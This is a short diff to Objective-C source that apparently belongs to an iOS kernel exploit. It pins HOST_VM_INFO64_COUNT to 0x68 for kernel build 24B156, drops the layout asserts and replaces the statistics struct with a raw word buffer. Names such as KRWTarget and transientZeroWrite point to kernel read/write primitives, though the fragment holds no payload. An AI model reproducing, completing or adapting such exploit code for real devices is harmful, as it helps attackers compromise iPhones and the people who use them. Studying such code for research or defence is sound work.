@@ -4,12 +4,13 @@
 #import <string.h>
 #import <unistd.h>
 
+// jinsb: the SDK in use (Xcode 26, iPhoneOS 26.5) still describes the pre-24B156
+// vm_statistics64 layout (0x3e words). The device kernel of 24B156 reports 0x68.
+#undef HOST_VM_INFO64_COUNT
+#define HOST_VM_INFO64_COUNT 0x68
+
 static const NSUInteger kHostVMInfo64PrimeCalls = 16;
 
-_Static_assert(sizeof(vm_statistics64_data_t) == 0x1a0,
-               "24B156 HOST_VM_INFO64 layout changed");
-_Static_assert(HOST_VM_INFO64_COUNT == 0x68,
-               "24B156 HOST_VM_INFO64 count changed");
 
 static BOOL UsesComposedExactWrite(const KRWTarget *target) {
     return target && target->transientZeroWrite;
@@ -24,7 +25,7 @@ static NSData *HostVMInfo64Copy(NSUInteger calls,
                                 kern_return_t *lastReturn,
                                 mach_msg_type_number_t *lastCount) {
     if (calls == 0) calls = 1;
-    vm_statistics64_data_t stats = {0};
+    uint32_t stats[0x68] = {0};
     kern_return_t result = KERN_FAILURE;
     mach_msg_type_number_t count = 0;
     for (NSUInteger index = 0; index < calls; ++index) {
